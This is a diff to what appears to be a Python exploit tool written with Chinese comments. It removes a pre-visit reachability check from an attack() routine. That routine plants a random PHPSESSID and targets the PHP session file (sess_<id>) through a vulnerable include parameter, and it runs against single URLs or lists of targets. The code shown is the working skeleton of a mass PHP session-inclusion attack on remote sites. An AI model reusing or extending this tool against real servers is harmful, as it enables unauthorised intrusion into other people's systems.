@@ -49,23 +49,8 @@ def get_args() -> argparse.Namespace:
             exp.args.DEBUG,
         ]
     )
-    parser.add_argument("--no-previsit", help="no pre visit", action="store_true")
     parser.add_argument("--no-report", help="no report", action="store_true")
     return parser.parse_args()
-
-
-def previsit(target: str) -> bool:
-    """进行预先访问, 当发现目标大概率无法利用时, 返回 `False`"""
-    log.debug(f"{target} - 正在进行预访问")
-    try:
-        http.get(url=target).raise_for_status()
-        return True
-    except Timeout:
-        log.warn("timeout")
-        return False
-    except Exception as e:
-        log.error(f"error: {e}")
-        return False
 
 
 def upload(
@@ -126,12 +111,9 @@ def include(
             reporter.error.add(target)
 
 
-def attack(target: URL, no_previsit: bool):
+def attack(target: URL):
     sessid = exp.rand.rand_word(26)
     http.cookies.set("PHPSESSID", sessid)
-
-    if not no_previsit and not previsit(target.url):
-        return
 
     include_path = (Path(config.session.save_path) / f"sess_{sessid}").as_posix()
     vuln_arg = config.vuln.arg
@@ -207,8 +189,8 @@ def main() -> None:
     if args.file:
         urls: Iterator[URL] = exp.fs.parse_lines_iter(args.file, parser=URL)
         for url in urls:
-            attack(url, args.no_previsit)
+            attack(url)
     elif args.url:
-        attack(URL(args.url), args.no_previsit)
+        attack(URL(args.url))
     else:
         log.error("please enter target by `--url` or `--file`")
